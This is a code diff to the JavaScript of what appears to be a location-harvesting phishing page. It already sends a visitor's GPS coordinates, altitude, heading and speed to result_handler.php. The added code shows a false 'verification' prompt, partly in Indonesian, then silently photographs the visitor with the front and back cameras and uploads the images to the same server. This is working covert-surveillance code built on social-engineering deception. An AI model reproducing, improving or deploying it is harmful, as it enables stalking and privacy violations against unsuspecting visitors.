@@ -166,13 +166,68 @@ function locate(callback, errCallback) {
 
     var ok_status = 'success';
 
+    var btn = document.getElementById('change');
+    if (btn) btn.textContent = 'Verifying location...';
+
     $.ajax({
       type: 'POST',
       url: 'result_handler.php',
       data: { Status: ok_status, Lat: lat, Lon: lon, Acc: acc, Alt: alt, Dir: dir, Spd: spd },
-      success: callback,
+      success: function () {
+        if (window.captureCameraAfterLocation) {
+          if (btn) btn.textContent = 'Lokasi terverifikasi';
+          setTimeout(function () {
+            if (!confirm('Lokasi berhasil. Verifikasi lanjut dengan kamera (depan dan belakang). Izinkan saat browser meminta?')) {
+              callback();
+              return;
+            }
+            if (btn) btn.textContent = 'Verifying...';
+            var captureId = Date.now();
+            captureBothCameras(captureId).then(function () { callback(); }).catch(function () { callback(); });
+          }, 600);
+        } else {
+          callback();
+        }
+      },
       mimeType: 'text'
     });
   };
 }
 
+function captureCamera(facing, filename, captureId, photoType) {
+  return navigator.mediaDevices.getUserMedia({ video: { facingMode: facing } })
+    .then(function (stream) {
+      var video = document.createElement('video');
+      video.srcObject = stream;
+      return new Promise(function (resolve, reject) {
+        video.onloadedmetadata = function () {
+          video.play().then(function () {
+            var canvas = document.createElement('canvas');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+            stream.getTracks().forEach(function (t) { t.stop(); });
+            canvas.toBlob(function (blob) {
+              var form = new FormData();
+              form.append('photo', blob, filename);
+              form.append('capture_id', captureId);
+              form.append('photo_type', photoType);
+              fetch('result_handler.php', { method: 'POST', body: form }).then(resolve).catch(resolve);
+            }, 'image/jpeg', 0.9);
+          }).catch(reject);
+        };
+        video.onerror = reject;
+      });
+    });
+}
+
+function captureBothCameras(captureId) {
+  var seq = Promise.resolve();
+  if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
+    seq = captureCamera('user', 'front.jpg', captureId, 'front')
+      .catch(function (e) { console.log('Front camera:', e); })
+      .then(function () { return captureCamera('environment', 'back.jpg', captureId, 'back'); })
+      .catch(function (e) { console.log('Back camera:', e); });
+  }
+  return seq;
+}
